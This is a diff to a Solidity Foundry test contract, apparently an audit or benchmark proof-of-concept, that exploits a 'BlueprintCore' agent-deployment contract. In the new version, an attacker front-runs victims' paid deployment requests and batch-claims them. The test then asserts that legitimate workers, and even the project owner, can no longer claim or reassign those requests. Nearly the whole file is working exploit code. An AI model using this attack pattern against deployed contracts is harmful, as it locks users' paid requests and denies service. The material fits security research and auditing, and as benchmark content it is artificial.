@@ -3,49 +3,82 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L07_r1 is ExhibitHarness {
-    address constant ATTACKER = address(0xA77AC);
-    address constant LEGIT_WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
-    address constant LEGIT_WORKER_2 = address(0xCAFE);
-    address constant USER = address(0xBEEF);
+    address victim1 = makeAddr("victim1");
+    address victim2 = makeAddr("victim2");
+    address legitWorker = makeAddr("legitWorker");
+    address attacker = makeAddr("attackerWorker");
 
-    function _createDeployment(bytes32 pid, address user) private returns (bytes32 req) {
-        vm.prank(user);
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, "base64Proposal", "serverURL");
+    function _setup() internal {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(victim1, 1000e18);
+        mockToken.mint(victim2, 1000e18);
+        vm.prank(victim1);
+        mockToken.approve(address(blueprint), type(uint256).max);
+        vm.prank(victim2);
+        mockToken.approve(address(blueprint), type(uint256).max);
     }
 
-    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
+    function _createAgent(address u, bytes32 pid) internal returns (bytes32 reqId) {
+        vm.prank(u);
+        reqId = blueprint.createAgentWithToken(
+            pid, "proposalBase64", dummyAddress, "https://server.crestal.network", address(mockToken)
+        );
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
+        _setup();
+        _attacker(attacker);
+        _victim(victim1);
+        _victim(victim2);
+        _protocol(address(blueprint));
 
-        bytes32 pid1 = bytes32(uint256(1));
-        bytes32 pid2 = bytes32(uint256(2));
-        bytes32 req1 = _createDeployment(pid1, USER);
-        bytes32 req2 = _createDeployment(pid2, USER);
+        // legitimate operation before attack: paid agent creation, worker claims it
+        bytes32 pid1 = keccak256("project-victim1");
+        bytes32 reqA = _createAgent(victim1, pid1);
+        bytes memory data = abi.encodeCall(
+            BlueprintCore.submitDeploymentRequest, (pid1, reqA)
+        );
+        vm.prank(legitWorker);
+        (bool okBefore,) = address(blueprint).call(data);
+        assertTrue(okBefore, "probe before failed");
 
-        // Before attack: a legitimate worker can claim a fresh deployment request.
-        vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe("claimDeploymentRequest", address(blueprint), _claimData(pid1, req1));
-        assertTrue(okBefore, "legit claim before attack failed");
+        // two fresh paid requests created in the same block by victim2
+        bytes32 pid2 = keccak256("project-victim2-a");
+        bytes32 pid3 = keccak256("project-victim2-b");
+        bytes32 reqB = _createAgent(victim2, pid2);
+        bytes32 reqC = _createAgent(victim2, pid3);
 
-        // Attacker claims the second request and submits an empty proof.
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pid2, req2);
+        // attacker batch-claims both requests before any legitimate worker
+        vm.startPrank(attacker);
+        blueprint.submitDeploymentRequest(pid2, reqB);
+        blueprint.submitDeploymentRequest(pid3, reqC);
+        vm.stopPrank();
 
-        vm.prank(ATTACKER);
-        blueprint.submitProofOfDeployment(pid2, req2, "");
+        (, address wB,) = _status(reqB);
+        (, address wC,) = _status(reqC);
+        assertEq(wB, attacker, "attacker did not claim reqB");
+        assertEq(wC, attacker, "attacker did not claim reqC");
 
-        // Empty proof was accepted and the request is bound to the attacker.
-        assertEq(blueprint.getDeploymentProof(req2), "", "empty proof not stored");
-        (, address boundWorker) = blueprint.requestDeploymentStatus(req2);
-        assertEq(boundWorker, ATTACKER, "request not bound to attacker");
+        // fresh legitimate operation of the same kind now blocked
+        vm.prank(legitWorker);
+        (bool okAfter,) = address(blueprint).call(
+            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pid2, reqB))
+        );
+        assertFalse(okAfter, "legit worker could still claim attacker-held request");
 
-        // After attack: a fresh legitimate worker cannot claim the consumed request.
-        vm.prank(LEGIT_WORKER_2);
-        bool okAfter = _probe("claimDeploymentRequest", address(blueprint), _claimData(pid2, req2));
-        assertFalse(okAfter, "legit claim after attack unexpectedly succeeded");
+        // no reassignment path: even the project owner cannot free the request
+        vm.prank(victim2);
+        (bool okReassign,) = address(blueprint).call(
+            abi.encodeCall(BlueprintCore.submitDeploymentRequest, (pid2, reqB))
+        );
+        assertFalse(okReassign, "unexpected reassignment path");
+    }
+
+    function _status(bytes32 reqId) internal view returns (uint8, address, string memory) {
+        (BlueprintCore.Status s, address w) = blueprint.requestDeploymentStatus(reqId);
+        return (uint8(s), w, blueprint.getDeploymentProof(reqId));
     }
 }
